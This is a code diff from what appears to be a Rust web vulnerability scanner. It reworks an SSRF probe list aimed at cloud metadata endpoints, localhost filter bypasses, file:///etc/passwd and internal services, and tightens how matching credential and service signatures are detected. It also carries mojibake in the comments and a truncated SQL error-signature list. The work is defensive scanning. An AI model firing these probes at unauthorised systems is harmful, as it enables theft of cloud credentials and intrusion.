             "http://169.254.169.254/latest/meta-data/",
             "AWS IMDSv1 metadata root",
@@ -2779,14 +4111,14 @@ async fn check_ssrf(
             &["#!/bin", "cloud-init", "Content-Type: multipart"],
             true,
         ),
-        // ── AWS DNS bypass (blocks 169.254.x.x but not DNS) ──────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ AWS DNS bypass (blocks 169.254.x.x but not DNS) Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "http://169.254.169.254.nip.io/latest/meta-data/",
             "AWS IMDSv1 via nip.io DNS bypass",
             &["ami-id", "instance-id", "iam/"],
             false,
         ),
-        // ── GCP metadata ──────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ GCP metadata Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "http://metadata.google.internal/computeMetadata/v1/",
             "GCP metadata (v1)",
@@ -2805,7 +4137,7 @@ async fn check_ssrf(
             &["computeMetadata"],
             true,
         ),
-        // ── Azure IMDS ────────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Azure IMDS Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
             "Azure IMDS",
@@ -2818,28 +4150,28 @@ async fn check_ssrf(
             ],
             true,
         ),
-        // ── DigitalOcean ──────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ DigitalOcean Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "http://169.254.169.254/metadata/v1.json",
             "DigitalOcean metadata",
             &["droplet_id", "hostname", "public_keys", "region"],
             true,
         ),
-        // ── Alibaba Cloud ─────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Alibaba Cloud Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "http://100.100.100.200/latest/meta-data/",
             "Alibaba Cloud metadata",
             &["instance-id", "eipv4", "region-id"],
             false,
         ),
-        // ── OpenStack ────────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ OpenStack Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "http://169.254.169.254/openstack/",
             "OpenStack metadata",
             &["content_id", "uuid", "availability_zone"],
             false,
         ),
-        // ── Localhost — standard ──────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Localhost Ã¢â‚¬â€ standard Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "http://127.0.0.1/",
             "localhost (127.0.0.1)",
@@ -2852,7 +4184,7 @@ async fn check_ssrf(
             &["apache", "nginx", "iis", "tomcat"],
             false,
         ),
-        // ── Localhost — IP representation bypasses ────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Localhost Ã¢â‚¬â€ IP representation bypasses Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         // Bypass WAFs/filters that only block "127.0.0.1" or "localhost"
         (
             "http://127.1/",
@@ -2915,7 +4247,7 @@ async fn check_ssrf(
             &["apache", "nginx", "iis"],
             false,
         ),
-        // ── Internal services — specific signatures ───────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Internal services Ã¢â‚¬â€ specific signatures Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "http://127.0.0.1:8080/",
             "localhost:8080",
@@ -2982,8 +4314,8 @@ async fn check_ssrf(
             &["<html", "{\"", "connected"],
             false,
         ),
-        // ── Protocol bypasses ─────────────────────────────────────────────────
-        // file:// — server fetches local file, response leaks content
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Protocol bypasses Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
+        // file:// Ã¢â‚¬â€ server fetches local file, response leaks content
         (
             "file:///etc/passwd",
             "file-scheme /etc/passwd",
@@ -3008,7 +4340,7 @@ async fn check_ssrf(
             &["root:x:0:0:", "/bin/bash"],
             false,
         ),
-        // ── Internal network ranges ───────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Internal network ranges Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         (
             "http://192.168.1.1/",
             "gateway 192.168.1.1",
@@ -3029,7 +4361,7 @@ async fn check_ssrf(
         ),
     ];
 
-    let mut cases: Vec<(Url, Vec<(String, String)>, String)> = Vec::new();
+    let mut cases: Vec<ProbeCase> = Vec::new();
 
     for url in crawled_urls {
         let pairs: Vec<(String, String)> = url
@@ -3048,15 +4380,10 @@ async fn check_ssrf(
         }
     }
 
-    for param in &ssrf_param_names {
-        cases.push((base_url.clone(), vec![], (*param).to_string()));
-    }
+    append_common_param_cases(&mut cases, base_url, crawled_urls, &ssrf_param_names, 4, 4);
 
-    // Cap cases to avoid long scan times — prefer crawled URL params (they're real)
-    let crawled_case_count = cases.iter().filter(|(u, _, _)| *u != *base_url).count();
-    if crawled_case_count == 0 {
-        cases.truncate(5); // only try top 5 generic params if no real params found
-    }
+    // Cap cases to avoid long scan times Ã¢â‚¬â€ prefer crawled URL params (they're real)
+    cases.truncate(8);
 
     'outer: for (url, orig_pairs, probe_key) in &cases {
         for (inject_url, probe_name, sigs, case_sensitive) in probes {
@@ -3065,7 +4392,7 @@ async fn check_ssrf(
                 continue;
             };
             let status = resp.status().as_u16();
-            // Accept 200, 403, 500 — server may return error but still leak content
+            // Accept 200, 403, 500 Ã¢â‚¬â€ server may return error but still leak content
             if status == 404 || status == 400 {
                 continue;
             }
@@ -3080,30 +4407,87 @@ async fn check_ssrf(
                 std::borrow::Cow::Owned(raw.to_lowercase())
             };
 
-            for sig in *sigs {
-                let sig_cmp = if *case_sensitive {
-                    sig.to_string()
+            if let Some(match_info) = ssrf_signature_match(&body_cmp, sigs, *case_sensitive) {
+                let first_sig = match_info
+                    .split(',')
+                    .next()
+                    .map(str::trim)
+                    .unwrap_or_default();
+                let first_sig_cmp = if *case_sensitive {
+                    first_sig.to_string()
                 } else {
-                    sig.to_lowercase()
+                    first_sig.to_lowercase()
                 };
-                if body_cmp.contains(sig_cmp.as_str()) {
-                    let idx = body_cmp.find(sig_cmp.as_str()).unwrap_or(0);
-                    let start = idx.saturating_sub(30);
-                    let end = (idx + 120).min(raw.len());
-                    findings.push(finding(
-                        rule, &probe_url, Some(probe_key.clone()), "active probe",
-                        format!(
-                            "SSRF confirmed: '{probe_key}' accepted '{inject_url}' ({probe_name}), response contains '{sig}': ...{}...",
-                            sample(&raw[start..end], 200)
-                        ),
-                    ));
-                    break 'outer;
-                }
+                let idx = body_cmp.find(first_sig_cmp.as_str()).unwrap_or(0);
+                let start = idx.saturating_sub(30);
+                let end = (idx + 120).min(raw.len());
+                findings.push(finding(
+                    rule, &probe_url, Some(probe_key.clone()), "active probe",
+                    format!(
+                        "SSRF confirmed: '{probe_key}' accepted '{inject_url}' ({probe_name}), response contains metadata/service signatures [{match_info}]: ...{}...",
+                        sample(&raw[start..end], 200)
+                    ),
+                ));
+                break 'outer;
             }
         }
     }
 
     findings
+}
+
+fn ssrf_signature_match(body: &str, signatures: &[&str], case_sensitive: bool) -> Option<String> {
+    let matches = signatures
+        .iter()
+        .filter(|sig| {
+            let needle = if case_sensitive {
+                (*sig).to_string()
+            } else {
+                sig.to_lowercase()
+            };
+            body.contains(needle.as_str())
+        })
+        .copied()
+        .collect::<Vec<_>>();
+
+    if matches.len() >= 2 {
+        return Some(matches.join(", "));
+    }
+
+    let only = matches.first().copied()?;
+    if is_strong_ssrf_signature(only) {
+        Some(only.to_string())
+    } else {
+        None
+    }
+}
+
+fn is_strong_ssrf_signature(signature: &str) -> bool {
+    matches!(
+        signature,
+        "AccessKeyId"
+            | "SecretAccessKey"
+            | "security-credentials"
+            | "computeMetadata"
+            | "azEnvironment"
+            | "vmId"
+            | "subscriptionId"
+            | "resourceId"
+            | "droplet_id"
+            | "public_keys"
+            | "content_id"
+            | "uuid"
+            | "root:x:0:0:"
+            | "/bin/bash"
+            | "[fonts]"
+            | "-ERR"
+            | "+PONG"
+            | "redis_version"
+            | "MongoDB"
+            | "PostgreSQL"
+            | "pg_hba.conf"
+            | "FATAL"
+    )
 }
 
 async fn check_open_redirect(
@@ -3230,7 +4614,7 @@ async fn check_sql_error_probe(
 
     // Comprehensive error signatures across all major databases (all lowercase)
     let sql_sigs: &[&str] = &[
-        // ── MySQL / MariaDB ──────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ MySQL / MariaDB Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "you have an error in your sql syntax",
         "warning: mysql_",
         "warning: mysqli_",
@@ -3241,7 +4625,7 @@ async fn check_sql_error_probe(
         "column count doesn't match value count",
         "commands out of sync",
         "unknown column",
-        // ── PostgreSQL ───────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ PostgreSQL Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "pg::syntaxerror",
         "pg::invalidtextrepresentation",
         "syntax error at or near",
@@ -3250,7 +4634,7 @@ async fn check_sql_error_probe(
         "operator does not exist: integer",
         "missing from-clause entry for table",
         "subquery must return only one column",
-        // ── MSSQL / Azure SQL ────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ MSSQL / Azure SQL Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "unclosed quotation mark after the character string",
         "quoted string not properly terminated",
         "microsoft ole db provider for sql server",
@@ -3265,7 +4649,7 @@ async fn check_sql_error_probe(
         "[sql server]",
         "[sqlserver]",
         "sql server error",
-        // ── Oracle ───────────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ Oracle Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "ora-00907",
         "ora-00911",
         "ora-01756",
@@ -3277,7 +4661,7 @@ async fn check_sql_error_probe(
         "ora-00936",
         "sql command not properly ended",
         "missing expression",
-        // ── SQLite ───────────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ SQLite Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "sqlite3::exception",
         "sqlite_error",
         "sqlite3.operationalerror",
@@ -3285,18 +4669,18 @@ async fn check_sql_error_probe(
         "unable to open database file",
         "no such column",
         "no such table",
-        // ── DB2 ─────────────────────────────────────────────────────────────
+        // Ã¢â€â‚¬Ã¢â€â‚¬ DB2 Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬Ã¢â€â‚¬
         "db2 sql error",
         "sqlcode=-",
         "cli driver incomplete connection string",
         "com.ibm.db2",
-        // ── Sybase ───────────────────────────────────────────────────────────
